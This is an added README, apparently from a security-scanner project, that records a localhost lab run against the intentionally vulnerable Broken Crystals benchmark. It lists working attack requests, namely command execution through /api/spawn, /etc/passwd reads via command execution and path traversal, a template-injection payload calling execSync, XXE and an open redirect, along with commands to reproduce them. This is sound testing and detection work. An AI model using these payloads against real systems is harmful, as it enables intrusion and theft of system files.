@@ -1,0 +1,57 @@
+# Broken Crystals lab evidence
+
+Local-only run against the intentionally vulnerable Broken Crystals benchmark.
+No target outside `127.0.0.1` was touched.
+
+- App: `neuralegion/brokencrystals@sha256:3bc197f0e932...`
+- Client: `neuralegion/brokencrystals-client@sha256:9f48285f1077...`
+- UI: `http://127.0.0.1:3000`
+- Harness commit: working tree (fixes on top of `bc42897`)
+
+## Confirmed issues
+
+All eight were reproduced unauthenticated with `poc.py`:
+
+| Severity | Issue | Request |
+|---|---|---|
+| CRITICAL | OS command execution (`id`) | `GET /api/spawn?command=id` |
+| CRITICAL | File read via command execution | `GET /api/spawn?command=cat%20/etc/passwd` |
+| CRITICAL | Arbitrary file read / traversal | `GET /api/file?path=/etc/passwd&type=text/plain` |
+| CRITICAL | doT SSTI, expression evaluation | `POST /api/render` body `{{=7*7}}` |
+| CRITICAL | doT SSTI to JavaScript execution | `POST /api/render` body `{{= ...execSync("id")... }}` |
+| CRITICAL | XXE file read | `POST /api/metadata` external entity |
+| HIGH | Secret exposure (DB URL, Google key) | `GET /api/config` |
+| HIGH | Open redirect | `GET /api/goto?url=https://evil.example` |
+
+The `/api/spawn` endpoint is not shell-based: it splits the value and calls
+`spawn(exec, args)`. Shell-metacharacter payloads therefore miss it, which is
+why `cmd_injection` gained a configurable `direct: true` mode with
+`baseline`/`control` values.
+
+## Reproduce
+
+```bash
+# 1. Start the local stack (compose file from vulnerable-apps/brokencrystals-demo)
+cd /path/to/brokencrystals-demo
+docker compose -f docker-compose.yaml up -d
+
+# 2. Run the PoC and build the evidence page
+cd examples/labs/evidence/brokencrystals
+python3 poc.py --base http://127.0.0.1:3000
+
+# 3. Capture screenshots (requires Chrome + Playwright)
+python3 screenshots.py --base http://127.0.0.1:3000
+```
+
+`poc.py` only executes `id`, reads `/etc/passwd`, and evaluates `7*7`. Secrets
+from `/api/config` are redacted before they are written to the HTML/JSON.
+
+## Harness coverage
+
+- `injection` detects the XXE on `/api/metadata` as `CRITICAL XXE LFI`.
+- `injection` now detects body SSTI on `/api/render`.
+- `cmd_injection` with `direct: true` detects `/api/spawn` execution.
+- `test_path_traversal` detects `/api/file?path=/etc/passwd`.
+- `test_open_redirect` detects `/api/goto?url=`.
+
+Screenshots are in `screenshots/`.
